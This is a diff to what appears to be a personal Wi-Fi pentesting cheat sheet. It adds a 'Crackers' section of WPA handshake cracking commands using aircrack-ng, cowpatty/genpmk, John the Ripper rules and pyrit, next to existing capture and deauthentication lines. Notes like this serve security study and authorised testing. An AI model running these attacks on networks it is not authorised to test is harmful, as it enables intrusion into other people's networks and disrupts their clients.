@@ -156,3 +156,27 @@ airodump-ng -c 3 --bssid <mac-address> -w clearcap mon0 : captuure data packet
 aireplay-ng -0 1 -a <bssid> -c <client mac address> mon0 : deauth with 1 packet
 
 aircrack-ng -0 -w /usr/share/wordlist/rockyou.txt wpa.cap
+
+# Crackers
+
+aircrack-ng -0 -w /usr/share/wordlist/rockyou.txt wpa.cap
+
+cowpatty -r <wpa.cap> -f <wordlist> -2 -s <essid>
+genpmk -f <wordlist> -d <hashes filename> -s <essid>
+cowpatty -r <wpa.cap> -d <hashes filename> -2 -s <essid>
+
+cd /pentest/passwords/john/
+nano john.conf : look out for second half of split passwords
+below add in $[0-9]$[0-9]$[0-9]
+./john --wordlist=<wordlist> --rules --stdout | aircrack-ng -0 -e <essid> -w - <wpa.cap>
+
+pyrit -r wpa.cap analyse
+pyrit -r wpa.cap -o wpastripped.cap strip
+pyrit -r wpastripped.cap -i
+pyrit -i password.lst import_passwords
+pyrit eval
+pyrit -e wifu create_essid
+pyrit eval
+pyrit batch
+pyrit -r wpastrip.cap attack_db
+
